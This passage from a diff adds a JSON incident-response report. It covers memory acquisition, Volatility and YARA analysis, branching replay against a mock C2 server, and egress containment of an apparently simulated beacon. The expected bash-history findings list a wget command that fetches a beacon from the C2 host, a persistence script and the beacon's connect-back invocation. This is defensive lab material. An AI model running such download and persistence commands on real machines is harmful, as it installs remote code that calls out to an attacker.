+        "local_service": "OK HTTP/1.1 200 OK",
+        "peer_10.64.0.2:4444": "FAIL",
+        "tcp_1.1.1.1:443": "FAIL",
+        "tcp_1.1.1.1:80": "FAIL"
+      }
+    },
+    {
+      "id": "acquisition",
+      "kind": "acquisition",
+      "title": "Acquire memory inside fork (AVML)",
+      "state": "RECORDED",
+      "status": "pass",
+      "status_detail": "avml 0.21.0 · 2143338528 B · AVML wall 48441 ms · copy-out 10729 ms",
+      "seq": 3,
+      "ledger_entry_hash": "22a8ecea52dcdb765d981e92d4a79ce551781843875c0172eadaa4e075290a3d",
+      "ledger_payload_hash": "e11b003b7b5730ae04929c25678344c2596492523ff712746001543f67de22ed",
+      "timestamp": "2026-12-30T00:57:30Z",
+      "evidence_ids": [
+        "ev:ledger:seq:3",
+        "ev:receipt:stage-acquire.json",
+        "ev:dump-metadata"
+      ],
+      "timings": {
+        "avml_wall_ms": 48441,
+        "copyout_ms": 10729,
+        "upload_ms": 692
+      },
+      "metrics": [
+        {
+          "label": "Acquisition wall",
+          "value": 48441,
+          "unit": "ms"
+        },
+        {
+          "label": "Copy-out",
+          "value": 10729,
+          "unit": "ms"
+        },
+        {
+          "label": "Upload",
+          "value": 692,
+          "unit": "ms"
+        },
+        {
+          "label": "Dump size",
+          "value": 2143338528,
+          "unit": "bytes"
+        },
+        {
+          "label": "Dump sha256",
+          "value": "4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7",
+          "unit": ""
+        },
+        {
+          "label": "Marker occurrences",
+          "value": 5,
+          "unit": ""
+        },
+        {
+          "label": "Tool",
+          "value": "avml 0.21.0",
+          "unit": ""
+        },
+        {
+          "label": "Tool sha256",
+          "value": "e75597dcdcaaa8475fdc61643effb050f72aaa9cff677c7271386a9781bf4460",
+          "unit": ""
+        }
+      ],
+      "checks": [
+        {
+          "id": "hash_match",
+          "label": "In-fork == out-of-fork sha256",
+          "status": "pass",
+          "detail": "hash_match=True · in=4f311005b6e0b4fa… · out=4f311005b6e0b4fa…"
+        },
+        {
+          "id": "provenance_marker",
+          "label": "Provenance marker present, other markers absent",
+          "status": "pass",
+          "detail": "provenance_marker_ok=True · marker_occurrences=5 · other_marker_occurrences=0"
+        },
+        {
+          "id": "copyout",
+          "label": "Copy-out to host",
+          "status": "pass",
+          "detail": "copyout_ms=10729"
+        }
+      ],
+      "missing": [],
+      "artifact": {
+        "path": "stage-acquire.json",
+        "sha256": "ca2682174ef359c0b432008d219a49a6a2e7d3367d038c5e03f8dd5a34993a4b",
+        "bytes": 1666
+      },
+      "receipt": {
+        "copyout_ms": 10729,
+        "dump_path": "/home/boxd/cases/inc-2/evidence/mem.lime",
+        "ended_at": "2026-12-30T00:57:15Z",
+        "fork_id": "mch_fa0043969cce0d947ccd",
+        "guest_ready_ms": 295,
+        "guest_transport": "ssh",
+        "hash_match": true,
+        "in_fork_path": "/var/tmp/mem-twin.lime",
+        "la57_flag": false,
+        "la57_lines": 0,
+        "marker_counts": {
+          "TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e": 5
+        },
+        "marker_occurrences": 5,
+        "marker_token": "TWINPROV_1e8ae0c908e2af474b1949c4f0e3b02e",
+        "other_marker_occurrences": 0,
+        "other_markers_checked": 0,
+        "other_markers_found": [],
+        "point_id": "pnt_e2db69a6cb7fbf71d1cb",
+        "proc_version": "Linux version 6.12.122+deb13-cloud-amd64 (debian-kernel@lists.debian.org) (x86_64-linux-gnu-gcc-14 (Debian 14.2.0-19) 14.2.0, GNU ld (GNU Binutils for Debian) 2.44) #1 SMP PREEMPT_DYNAMIC Debian 6.12.122-1 (2026-12-15)",
+        "provenance_marker_ok": true,
+        "sha256_in_fork": "4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7",
+        "sha256_out_of_fork": "4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7",
+        "size_bytes": 2143338528,
+        "size_in_fork_bytes": 2143338528,
+        "source": "/proc/kcore",
+        "started_at": "2026-12-30T00:56:26Z",
+        "tool": "avml",
+        "tool_sha256": "e75597dcdcaaa8475fdc61643effb050f72aaa9cff677c7271386a9781bf4460",
+        "tool_size_bytes": 7581584,
+        "tool_version": "0.21.0",
+        "upload_ms": 692,
+        "wall_ms": 48441,
+        "worker": "worker-0"
+      }
+    },
+    {
+      "id": "coverage",
+      "kind": "acquisition#coverage",
+      "title": "Memory coverage manifest (coverage.json)",
+      "state": "NOT RUN",
+      "status": "not-run",
+      "status_detail": "coverage.json / coverage_ok not recorded in this case (pre-hardening acquisition payload)",
+      "seq": null,
+      "ledger_entry_hash": null,
+      "ledger_payload_hash": null,
+      "timestamp": null,
+      "evidence_ids": [],
+      "timings": {},
+      "metrics": [],
+      "checks": [],
+      "missing": [
+        "coverage.json manifest (coverage_ok / coverage_sha256 not in ledger)"
+      ],
+      "artifact": null,
+      "receipt": null
+    },
+    {
+      "id": "analysis",
+      "kind": "analysis",
+      "title": "Analyse memory (Volatility 3 + YARA)",
+      "state": "RECORDED",
+      "status": "pass",
+      "status_detail": "ground truth match · wall 71711 ms · peak RSS 2107988 KiB · analyst twin-b",
+      "seq": 4,
+      "ledger_entry_hash": "877a08d2ffdf1f11932f3111d9088a73a53ea2d7ff33f03544c83d0ce315e90a",
+      "ledger_payload_hash": "aedc74161bec9f872c2ec87322c7d67915875d19aecadfa7e4c9e47f798da451",
+      "timestamp": "2026-12-30T00:58:43Z",
+      "evidence_ids": [
+        "ev:ledger:seq:4",
+        "ev:receipt:stage-analyze.json"
+      ],
+      "timings": {
+        "analysis_wall_ms": 71711,
+        "yara_wall_ms": 3145,
+        "peak_rss_kb": 2107988
+      },
+      "metrics": [
+        {
+          "label": "Analysis wall",
+          "value": 71711,
+          "unit": "ms"
+        },
+        {
+          "label": "YARA wall",
+          "value": 3145,
+          "unit": "ms"
+        },
+        {
+          "label": "Peak RSS",
+          "value": 2107988,
+          "unit": "KiB"
+        },
+        {
+          "label": "Volatility 3",
+          "value": "2.28.2",
+          "unit": ""
+        },
+        {
+          "label": "ISF",
+          "value": "6.12.122+deb13-cloud-amd64.json · a4c9265a256f2c3b…",
+          "unit": ""
+        },
+        {
+          "label": "Rules",
+          "value": "twin_beacon.yar · 76aa63d9cffaaf09…",
+          "unit": ""
+        },
+        {
+          "label": "pslist rows",
+          "value": 105,
+          "unit": ""
+        },
+        {
+          "label": "bash rows",
+          "value": 8,
+          "unit": ""
+        },
+        {
+          "label": "sockstat rows",
+          "value": 231,
+          "unit": ""
+        },
+        {
+          "label": "malfind rows",
+          "value": 0,
+          "unit": ""
+        },
+        {
+          "label": "YARA rule hits",
+          "value": 1,
+          "unit": ""
+        },
+        {
+          "label": "YARA string hits",
+          "value": 4819,
+          "unit": ""
+        },
+        {
+          "label": "Analyst location",
+          "value": "twin-b",
+          "unit": "",
+          "note": "boxd-host (twin-b); analysis ran on the host, not an isolated analyst OCI machine"
+        }
+      ],
+      "checks": [
+        {
+          "id": "banner_match",
+          "label": "Kernel banner matches expected",
+          "status": "pass",
+          "detail": "banner_match=True · expect=Linux version 6.12.122+deb13-cloud-amd64"
+        },
+        {
+          "id": "pslist_match",
+          "label": "Process list contains expected processes",
+          "status": "pass",
+          "detail": "pslist_rows=105 · expect=['beacon', 'apache2', 'mariadbd']"
+        },
+        {
+          "id": "bash_match",
+          "label": "Bash history matches ground truth",
+          "status": "pass",
+          "detail": "bash_rows=8 · expect=4 commands"
+        },
+        {
+          "id": "malfind",
+          "label": "malfind result as expected",
+          "status": "pass",
+          "detail": "malfind_rows=0 · expected=empty"
+        },
+        {
+          "id": "yara_match",
+          "label": "YARA rule matched",
+          "status": "pass",
+          "detail": "rule_hits=1 · string_hits=4819 · rules=['Twin_Benign_Beacon_Strings']"
+        },
+        {
+          "id": "ground_truth",
+          "label": "Ground truth evaluation",
+          "status": "pass",
+          "detail": "ground_truth_evaluated=True · ground_truth_match=True"
+        }
+      ],
+      "missing": [],
+      "artifact": {
+        "path": "stage-analyze.json",
+        "sha256": "e99dd3b982b51c021ed58b73ff585c5dbb1a6a77bc7ec1b08a1a20213a94f147",
+        "bytes": 5683
+      },
+      "receipt": {
+        "analyst_location": "boxd-host (twin-b); analysis ran on the host, not an isolated analyst OCI machine",
+        "analyst_machine_id": "twin-b",
+        "banner_match": true,
+        "dump_path": "/home/boxd/cases/inc-2/evidence/mem.lime",
+        "dump_sha256": "4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7",
+        "dump_size_bytes": 2143338528,
+        "findings": {
+          "banner": "0x65cac38\tLinux version 6.12.122+deb13-cloud-amd64 (debian-kernel@lists.debian.org) (x86_64-linux-gnu-gcc-14 (Debian 14.2.0-19) 14.2.0, GNU ld (GNU Binutils for Debian) 2.44) #1 SMP PREEMPT_DYNAMIC Debian 6.12.122-1 (2026-12-15)",
+          "banner_expect": "Linux version 6.12.122+deb13-cloud-amd64",
+          "banner_match": true,
+          "bash_expect": [
+            "wget -qO /tmp/beacon http://10.64.0.2:4444/beacon",
+            "bash /tmp/persistence.sh",
+            "/opt/beacon/beacon --host 10.64.0.2 --port 4444 --attempts 3 --log /var/log/twin-beacon.log",
+            "cat /etc/cron.d/twin-beacon"
+          ],
+          "bash_match": true,
+          "bash_rows": 8,
+          "ground_truth_evaluated": true,
+          "ground_truth_match": true,
+          "header_only_guard": true,
+          "malfind_expected": "empty",
+          "malfind_match": true,
+          "malfind_rows": 0,
+          "pslist_expect": [
+            "beacon",
+            "apache2",
+            "mariadbd"
+          ],
+          "pslist_match": true,
+          "pslist_rows": 105,
+          "sockstat_expect": [],
+          "sockstat_match": null,
+          "sockstat_rows": 231,
+          "yara_match": true,
+          "yara_rule_expect": "Twin_Benign_Beacon_Strings",
+          "yara_rule_hits": 1,
+          "yara_rules_matched": [
+            "Twin_Benign_Beacon_Strings"
+          ],
+          "yara_string_hits": 4819,
+          "yara_strings_expect": [
+            "TWIN_BENIGN_BEACON_MARKER_7f3a9c",
+            "TWIN-BENIGN-BEACON v1"
+          ]
+        },
+        "isf_file": "6.12.122+deb13-cloud-amd64.json",
+        "isf_sha256": "a4c9265a256f2c3b2da6f3b443ecd408c66d4146b0642c3c65315ca6a64054e7",
+        "output_sha256": "87cc6f81a5b43fea9d7be6ff058ff9003b06bcb04451c286e4ff3f8a2dd4f90f",
+        "outputs": [
+          {
+            "bytes": 1885,
+            "file": "banners.txt",
+            "sha256": "3b183d26a5dfcb8d998bd7e40afc4d8e40f14a4ea04acd770b0377bd7d8103dc"
+          },
+          {
+            "bytes": 790,
+            "file": "bash.txt",
+            "sha256": "baa99fb879f4266464c9312fbc1cb28efc5f5a05fbe9455954e0bfbc4bb9f270"
+          },
+          {
+            "bytes": 97,
+            "file": "malfind.txt",
+            "sha256": "d131e9a444c41ed21dc83831ce93411eb6ce22582fa47a29a34f07b17e996b72"
+          },
+          {
+            "bytes": 4582,
+            "file": "psaux.txt",
+            "sha256": "4debda318e4d0c4169a03afefda05bff13a930c497c49c6a7c3ede3855c19735"
+          },
+          {
+            "bytes": 9185,
+            "file": "pslist.txt",
+            "sha256": "326ba72ab70d02e9a0a2c6e7564ff6cd242115dc28bbdf983eda462e2ceccb7b"
+          },
+          {
+            "bytes": 26598,
+            "file": "sockstat.txt",
+            "sha256": "8ac325b3e1bed979f29c760a084ee8440c7752da4e855e9cf1ac09e6ca66a75f"
+          },
+          {
+            "bytes": 225823,
+            "file": "yara.txt",
+            "sha256": "28298df7c00afbeb2fe28e35d98f8a66bd3d88a0c8a5f530cbe6bc57072cdc07"
+          }
+        ],
+        "path": "efi-stock",
+        "peak_rss_kb": 2107988,
+        "plugin_errors": [],
+        "plugin_results": [
+          {
+            "max_rss_kb": 325664,
+            "output_bytes": 1885,
+            "output_file": "banners.txt",
+            "output_sha256": "3b183d26a5dfcb8d998bd7e40afc4d8e40f14a4ea04acd770b0377bd7d8103dc",
+            "plugin": "banners",
+            "rc": 0,
+            "rows": 8,
+            "wall_ms": 13853
+          },
+          {
+            "max_rss_kb": 513516,
+            "output_bytes": 9185,
+            "output_file": "pslist.txt",
+            "output_sha256": "326ba72ab70d02e9a0a2c6e7564ff6cd242115dc28bbdf983eda462e2ceccb7b",
+            "plugin": "linux.pslist",
+            "rc": 0,
+            "rows": 105,
+            "wall_ms": 5326
+          },
+          {
+            "max_rss_kb": 513548,
+            "output_bytes": 4582,
+            "output_file": "psaux.txt",
+            "output_sha256": "4debda318e4d0c4169a03afefda05bff13a930c497c49c6a7c3ede3855c19735",
+            "plugin": "linux.psaux",
+            "rc": 0,
+            "rows": 105,
+            "wall_ms": 5037
+          },
+          {
+            "max_rss_kb": 512956,
+            "output_bytes": 790,
+            "output_file": "bash.txt",
+            "output_sha256": "baa99fb879f4266464c9312fbc1cb28efc5f5a05fbe9455954e0bfbc4bb9f270",
+            "plugin": "linux.bash",
+            "rc": 0,
+            "rows": 8,
+            "wall_ms": 4508
+          },
+          {
+            "max_rss_kb": 777420,
+            "output_bytes": 26598,
+            "output_file": "sockstat.txt",
+            "output_sha256": "8ac325b3e1bed979f29c760a084ee8440c7752da4e855e9cf1ac09e6ca66a75f",
+            "plugin": "linux.sockstat",
+            "rc": 0,
+            "rows": 231,
+            "wall_ms": 13292
+          },
+          {
+            "max_rss_kb": 840072,
+            "output_bytes": 97,
+            "output_file": "malfind.txt",
+            "output_sha256": "d131e9a444c41ed21dc83831ce93411eb6ce22582fa47a29a34f07b17e996b72",
+            "plugin": "linux.malfind",
+            "rc": 0,
+            "rows": 0,
+            "wall_ms": 26544
+          }
+        ],
+        "plugins": [
+          "banners",
+          "linux.pslist",
+          "linux.psaux",
+          "linux.bash",
+          "linux.sockstat",
+          "linux.malfind"
+        ],
+        "rules_file": "twin_beacon.yar",
+        "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+        "volatility_version": "2.28.2",
+        "wall_ms": 71711,
+        "yara": {
+          "max_rss_kb": 2107988,
+          "output_file": "yara.txt",
+          "output_sha256": "28298df7c00afbeb2fe28e35d98f8a66bd3d88a0c8a5f530cbe6bc57072cdc07",
+          "rc": 0,
+          "rule_hits": 1,
+          "rules_matched": [
+            "Twin_Benign_Beacon_Strings"
+          ],
+          "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+          "string_hits": 4819,
+          "wall_ms": 3145
+        }
+      }
+    },
+    {
+      "id": "replay",
+      "kind": "replay",
+      "title": "Branching replay (R1 / R2 / R1b)",
+      "state": "RECORDED",
+      "status": "pass",
+      "status_detail": "differential 1/1 runs · R1 0/3 answered · R2 8/5 · R1b 7/5",
+      "seq": 5,
+      "ledger_entry_hash": "87abcee205a5d8dc04a6e929f5a6198323aaf1e2e94f40a949632f59672282d1",
+      "ledger_payload_hash": "80d6311cd7ae4df44edc9086639384a944807509467c13c70a5b43bef77728bd",
+      "timestamp": "2026-12-30T00:59:24Z",
+      "evidence_ids": [
+        "ev:ledger:seq:5",
+        "ev:receipt:stage-replay.json"
+      ],
+      "timings": {
+        "replay_runs": 1,
+        "fork_ms_r1": 250,
+        "disk_copy_ms_r1": 15,
+        "guest_ready_ms_r1": 1621,
+        "fork_ms_r2": 207,
+        "disk_copy_ms_r2": 15,
+        "guest_ready_ms_r2": 1473,
+        "fork_ms_r1b": 188,
+        "disk_copy_ms_r1b": 24,
+        "guest_ready_ms_r1b": 1509
+      },
+      "metrics": [
+        {
+          "label": "Replay runs",
+          "value": 1,
+          "unit": ""
+        },
+        {
+          "label": "R1 attempts / answered",
+          "value": "3 / 0",
+          "unit": ""
+        },
+        {
+          "label": "R2 attempts / answered",
+          "value": "5 / 8",
+          "unit": ""
+        },
+        {
+          "label": "R1b attempts / answered",
+          "value": "5 / 7",
+          "unit": ""
+        },
+        {
+          "label": "Conntrack method",
+          "value": "flush",
+          "unit": ""
+        },
+        {
+          "label": "Attempt log sha256",
+          "value": "04b3e19465b45e0b33e2b39ebdb7f3d66f17e8579f9d21672fb824d8b0e885b6",
+          "unit": ""
+        },
+        {
+          "label": "Mock C2",
+          "value": "10.64.0.2:4444 · mch_703568cfcdbe9bee80b0",
+          "unit": ""
+        },
+        {
+          "label": "Machines left after replay",
+          "value": 2,
+          "unit": ""
+        }
+      ],
+      "checks": [
+        {
+          "id": "r1_blocked",
+          "label": "R1 isolated branch: 0 answered",
+          "status": "pass",
+          "detail": "R1 attempts=3 · answered=0 · egress=eth0=none · network=fresh isolated network per run (twin-iso-r<run>-<ts>)"
+        },
+        {
+          "id": "r2_answered",
+          "label": "R2 control branch: mock C2 answered",
+          "status": "pass",
+          "detail": "R2 attempts=5 · answered=8 · egress=eth0=all · network=p1-open"
+        },
+        {
+          "id": "r1b_same_network",
+          "label": "R1b same-network probe: still answered (egress is not lateral isolation)",
+          "status": "pass",
+          "detail": "R1b attempts=5 · answered=7 · egress=eth0=none · network=p1-open"
+        },
+        {
+          "id": "conntrack",
+          "label": "Conntrack handled",
+          "status": "pass",
+          "detail": "method=flush · handled=sudo -n conntrack -F per run (table emptied=false, exit 1: conntrack v1.4.8 (conntrack-tools): Operation failed: invalid parameters; conntrack-tools 1.4.8 on kernel 6.18 prints 'invalid parameters' after emptying the table; host nf_conntrack does not show guest→guest 10.64.0.x traffic on this cluster, so the flush is belt-and-braces)"
+        },
+        {
+          "id": "differential",
+          "label": "Branch differential",
+          "status": "pass",
+          "detail": "differential=True · differential_ok=True · runs=1/1"
+        }
+      ],
+      "missing": [
+        "raw mock-C2 attempt log content (attempt_log_sha256 recorded only)"
+      ],
+      "artifact": {
+        "path": "stage-replay.json",
+        "sha256": "0981ab132ce011d3010bba801061ed6c15b27b85bb5a0d695262618be8a624ea",
+        "bytes": 6519
+      },
+      "receipt": {
+        "attempt_log_sha256": "04b3e19465b45e0b33e2b39ebdb7f3d66f17e8579f9d21672fb824d8b0e885b6",
+        "c2_ip": "10.64.0.2",
+        "c2_machine_id": "mch_703568cfcdbe9bee80b0",
+        "c2_port": 4444,
+        "conntrack_handled": "sudo -n conntrack -F per run (table emptied=false, exit 1: conntrack v1.4.8 (conntrack-tools): Operation failed: invalid parameters; conntrack-tools 1.4.8 on kernel 6.18 prints 'invalid parameters' after emptying the table; host nf_conntrack does not show guest→guest 10.64.0.x traffic on this cluster, so the flush is belt-and-braces)",
+        "conntrack_method": "flush",
+        "conntrack_rcs": [
+          1
+        ],
+        "control_network": "p1-open",
+        "differential": true,
+        "differential_ok": true,
+        "differential_runs": "1/1",
+        "egress_rules": {
+          "r1": "eth0=none",
+          "r1b": "eth0=none",
+          "r2": "eth0=all"
+        },
+        "event_anchor": {
+          "events_seen": 31,
+          "first_at": 7025,
+          "last_at": 7074,
+          "last_what": "disk-removed",
+          "source": "vx cluster events --json"
+        },
+        "guest_transport": "auto",
+        "machines_left": 2,
+        "networks": {
+          "r1": "fresh isolated network per run (twin-iso-r<run>-<ts>)",
+          "r1b": "p1-open",
+          "r2": "p1-open"
+        },
+        "of_machine": "mch_f2803f3e902f7cb7a5de",
+        "point_id": "pnt_e2db69a6cb7fbf71d1cb",
+        "r1_answered": [
+          0
+        ],
+        "r1_attempts": [
+          3
+        ],
+        "r1_attempts_blocked": 3,
+        "r1_total_answered": 0,
+        "r1_total_attempts": 3,
+        "r1_twin_ids": [
+          "mch_67eb95f6a4ed80fcfdb6"
+        ],
+        "r1b_answered": [
+          7
+        ],
+        "r1b_attempts": [
+          5
+        ],
+        "r1b_same_network_reached": true,
+        "r1b_total_answered": 7,
+        "r1b_total_attempts": 5,
+        "r1b_twin_ids": [
+          "mch_29cb77760ae6b7bd227d"
+        ],
+        "r2_answered": [
+          8
+        ],
+        "r2_attempts": [
+          5
+        ],
+        "r2_attempts_answered": 8,
+        "r2_total_answered": 8,
+        "r2_total_attempts": 5,
+        "r2_twin_ids": [
+          "mch_dbc4dda8d93d7fef407a"
+        ],
+        "run_errors": [],
+        "runs": 1,
+        "runs_detail": [
+          {
+            "branches": [
+              {
+                "active_opens_t0": 2451,
+                "active_opens_t1": 2454,
+                "answered": 0,
+                "attempts": 3,
+                "beacon_alive": true,
+                "branch": "r1",
+                "disk_copy_ms": 15,
+                "egress": "eth0=none",
+                "fork_ms": 250,
+                "guest_ready_ms": 1621,
+                "ip": "10.64.0.4",
+                "name": "twin-r1-1-1798592330",
+                "network_fresh": true,
+                "network_id": "net_f6461a15fb812cb2c9af",
+                "network_name": "twin-iso-r1-1798592330",
+                "ps_beacon": "13461 beacon          /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log;",
+                "sent_delta": 0,
+                "ss_4444": "TIME-WAIT 0      0          10.64.0.3:58816      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:57208      10.64.0.2:4444 ;",
+                "transport": "ssh",
+                "twin_id": "mch_67eb95f6a4ed80fcfdb6",
+                "worker": "worker-0"
+              },
+              {
+                "active_opens_t0": 2452,
+                "active_opens_t1": 2457,
+                "answered": 8,
+                "attempts": 5,
+                "beacon_alive": true,
+                "branch": "r2",
+                "disk_copy_ms": 15,
+                "egress": "eth0=all",
+                "fork_ms": 207,
+                "guest_ready_ms": 1473,
+                "ip": "10.64.0.5",
+                "name": "twin-r2-1-1798592330",
+                "network_fresh": false,
+                "network_id": "net_ac8aa2ccad3936ac84b9",
+                "network_name": "p1-open",
+                "ps_beacon": "13461 beacon          /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log;",
+                "sent_delta": 5,
+                "ss_4444": "TIME-WAIT 0      0          10.64.0.3:58816      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:57208      10.64.0.2:4444 ;",
+                "transport": "ssh",
+                "twin_id": "mch_dbc4dda8d93d7fef407a",
+                "worker": "worker-0"
+              },
+              {
+                "active_opens_t0": 2451,
+                "active_opens_t1": 2456,
+                "answered": 7,
+                "attempts": 5,
+                "beacon_alive": true,
+                "branch": "r1b",
+                "disk_copy_ms": 24,
+                "egress": "eth0=none",
+                "fork_ms": 188,
+                "guest_ready_ms": 1509,
+                "ip": "10.64.0.6",
+                "name": "twin-r1b-1-1798592330",
+                "network_fresh": false,
+                "network_id": "net_ac8aa2ccad3936ac84b9",
+                "network_name": "p1-open",
+                "ps_beacon": "13461 beacon          /opt/beacon/beacon --host 10.64.0.2 --port 4444 --loop --delay 2 --log /var/log/twin-beacon.log;",
+                "sent_delta": 5,
+                "ss_4444": "TIME-WAIT 0      0          10.64.0.3:58816      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:46110      10.64.0.2:4444 ;TIME-WAIT 0      0          10.64.0.3:57208      10.64.0.2:4444 ;",
+                "transport": "ssh",
+                "twin_id": "mch_29cb77760ae6b7bd227d",
+                "worker": "worker-0"
+              }
+            ],
+            "conntrack_rc": 1,
+            "differential_ok": true,
+            "point_id": "pnt_e2db69a6cb7fbf71d1cb",
+            "run": 1,
+            "run_start_utc": "2026-12-30T00:58:50Z",
+            "window_seconds": 10
+          }
+        ],
+        "runs_ok": 1,
+        "scope_note": "R1 is isolated because it is on a fresh network with egress none; R1b on the mock-C2 network with egress none still reaches the mock C2 — egress rules are outbound-internet only, a separate network is the isolation",
+        "static_evidence": {
+          "analysis_path": "efi-stock",
+          "analyst_machine_id": "twin-b",
+          "banner_match": true,
+          "bash_rows": 8,
+          "dump_sha256": "4f311005b6e0b4fa736217e72f923fdfa03a601987f7b857820c8ef27b6144d7",
+          "dump_size_bytes": 2143338528,
+          "ground_truth_match": true,
+          "isf_sha256": "a4c9265a256f2c3b2da6f3b443ecd408c66d4146b0642c3c65315ca6a64054e7",
+          "malfind_rows": 0,
+          "peak_rss_kb": 2107988,
+          "pslist_rows": 105,
+          "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+          "sockstat_rows": 231,
+          "volatility_version": "2.28.2",
+          "wall_ms": 71711,
+          "yara_rule_hits": 1,
+          "yara_rules_matched": [
+            "Twin_Benign_Beacon_Strings"
+          ],
+          "yara_string_hits": 4819
+        },
+        "static_evidence_note": "YARA/Vol3 findings come from the acquisition dump analysed in this case (state.last_analysis); the replay branches themselves are live behavioural probes",
+        "window_seconds": 10
+      }
+    },
+    {
+      "id": "containment",
+      "kind": "containment",
+      "title": "Contain original (cut outbound internet)",
+      "state": "RECORDED",
+      "status": "pass",
+      "status_detail": "egress all → none in 12 ms · curl blocked_timeout · DNS nxdomain · original HTTP 200 · outbound-only (peer reachable=True)",
+      "seq": 6,
+      "ledger_entry_hash": "6a7d3ac004b047943dd6fd09118ea99792cde8c02597c3c75716aaf7b0ae03e8",
+      "ledger_payload_hash": "6eb43572e66c050f3343457192ee54c40345b5ccc207fd8839568aa0139f220e",
+      "timestamp": "2026-12-30T00:59:32Z",
+      "evidence_ids": [
+        "ev:ledger:seq:6",
+        "ev:receipt:stage-contain.json"
+      ],
+      "timings": {
+        "flip_ms": 12,
+        "restore_ms": 7
+      },
+      "metrics": [
+        {
+          "label": "Egress flip",
+          "value": 12,
+          "unit": "ms"
+        },
+        {
+          "label": "Egress before → after",
+          "value": "all → none",
+          "unit": ""
+        },
+        {
+          "label": "Outbound curl",
+          "value": "blocked_timeout",
+          "unit": ""
+        },
+        {
+          "label": "External DNS",
+          "value": "nxdomain",
+          "unit": ""
+        },
+        {
+          "label": "Original HTTP",
+          "value": "200",
+          "unit": ""
+        },
+        {
+          "label": "Original running",
+          "value": true,
+          "unit": ""
+        },
+        {
+          "label": "Beacon pid",
+          "value": "13461",
+          "unit": ""
+        },
+        {
+          "label": "Same-network peer reachable",
+          "value": true,
+          "unit": "",
+          "note": "egress none cuts outbound internet only — not lateral isolation"
+        },
+        {
+          "label": "C2 hits during containment",
+          "value": 4,
+          "unit": ""
+        },
+        {
+          "label": "Egress restored",
+          "value": true,
+          "unit": ""
+        },
+        {
+          "label": "Check output sha256",
+          "value": "68421a9ffd6e2cbff207eed71f098653e743eb6c83adbc6a4ba370ff64ac90d7",
+          "unit": ""
+        }
+      ],
+      "checks": [
+        {
+          "id": "egress_flip",
+          "label": "Egress flipped all → none via API",
+          "status": "pass",
+          "detail": "all → none · flip_ms=12"
+        },
+        {
+          "id": "outbound_curl",
+          "label": "Outbound curl blocked",
+          "status": "pass",
+          "detail": "curl_result=blocked_timeout"
+        },
+        {
+          "id": "dns",
+          "label": "External DNS fails",
+          "status": "pass",
+          "detail": "dns_result=nxdomain"
+        },
+        {
+          "id": "original_health",
+          "label": "Original keeps serving locally",
+          "status": "pass",
+          "detail": "http=200 · running=True · beacon_pid=13461"
+        },
+        {
+          "id": "lateral",
+          "label": "Same-network peer still reachable (documented limitation)",
+          "status": "inconclusive",
+          "detail": "same_network_peer_reachable=True · outbound_only=True · lateral_isolation=False · c2_hits_during=4"
+        }
+      ],
+      "missing": [],
+      "artifact": {
+        "path": "stage-contain.json",
+        "sha256": "994de789f4e40e7f6ba526ed9af9c7b2c20350bce36c15d5f6c9775f3ac7c128",
+        "bytes": 3155
+      },
+      "receipt": {
+        "beacon_pid_after": "13461",
+        "beacon_pid_before": "13461",
+        "beacon_process": "beacon",
+        "c2_hits_during": 4,
+        "c2_machine_id": "mch_703568cfcdbe9bee80b0",
+        "check_output_sha256": "68421a9ffd6e2cbff207eed71f098653e743eb6c83adbc6a4ba370ff64ac90d7",
+        "checks": {
+          "contained": {
+            "beacon_pid": "13461",
+            "c2_hits_during": 4,
+            "curl_raw": "http=000 rc=28",
+            "curl_result": "blocked_timeout",
+            "dns_raw": "",
+            "dns_rc": 2,
+            "dns_result": "nxdomain",
+            "egress": "none",
+            "local_health": "allowed_http_200",
+            "local_health_raw": "http=200 rc=0",
+            "original_http_health": "200",
+            "original_still_running": true,
+            "peer_c2_to_victim_http": "200",
+            "peer_victim_to_c2": "ok",
+            "phase": "running",
+            "same_network_peer_reachable": true
+          },
+          "pre": {
+            "beacon_pid": "13461",
+            "curl_raw": "http=301 rc=0",
+            "curl_result": "allowed",
+            "dns_raw": "2606:4700:10::ac42:93f3 example.com 2606:4700:10::6814:179a example.com",
+            "dns_rc": 0,
+            "dns_result": "resolved",
+            "egress": "all",
+            "local_health": "allowed_http_200",
+            "local_health_raw": "http=200 rc=0",
+            "peer_c2_to_victim_http": "200",
+            "peer_victim_to_c2": "ok"
+          },
+          "restore": {
+            "egress_restored": "all",
+            "restore_curl_raw": "http=301 rc=0",
+            "restore_curl_result": "allowed",
+            "restore_dns_raw": "2606:4700:10::6814:179a example.com 2606:4700:10::ac42:93f3 example.com",
+            "restore_dns_rc": 0,
+            "restore_dns_result": "resolved",
+            "restore_ms": 7,
+            "restore_ok": true
+          }
+        },
+        "contained_ok": true,
+        "curl_result": "blocked_timeout",
+        "dns_probe": "resolvectl flush-caches + getent hosts example.com",
+        "dns_result": "nxdomain",
+        "egress_after": "none",
+        "egress_before": "all",
+        "egress_initial": "all",
+        "egress_restored": true,
+        "event_anchor": {
+          "events_seen": 2,
+          "first_at": 7075,
+          "last_at": 7076,
+          "last_what": "changed",
+          "source": "vx cluster events --json"
+        },
+        "external_url": "http://1.1.1.1/",
+        "flip_ms": 12,
+        "guest_transport": "ssh",
+        "lateral_isolation": false,
+        "local_health_url": "http://127.0.0.1:8080/login.php",
+        "machine_id": "mch_f2803f3e902f7cb7a5de",
+        "machine_ip": "10.64.0.3",
+        "net": "eth0",
+        "original_http_health": "200",
+        "original_still_running": true,
+        "outbound_only": true,
+        "pass": true,
+        "pre_ok": true,
+        "reset_to_all_before_trial": false,
+        "restore_requested": true,
+        "same_network_peer_reachable": true,
